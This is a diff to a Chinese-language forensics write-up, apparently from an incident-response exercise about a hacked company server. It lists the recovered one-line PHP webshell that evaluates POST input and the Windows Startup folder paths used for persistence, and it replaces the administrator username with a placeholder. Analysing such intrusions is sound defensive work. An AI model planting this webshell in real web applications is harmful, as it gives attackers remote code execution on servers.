@@ -42,7 +42,7 @@ A 集团应用服务器被黑客入侵，Web 应用被上传恶意软件，系�
 ## 任务5: 后门文件内容 + 启动项
 - 一句话木马：`<?php @eval($_POST['hbrj']);?>`
 - 启动项位置：
-  - `C:\Users\Administrator\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup`
+  - `C:\Users\<USER>\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup`
   - `C:\ProgramData\Microsoft\Windows\Start Menu\Programs\StartUp`
 
 ## 经验提炼
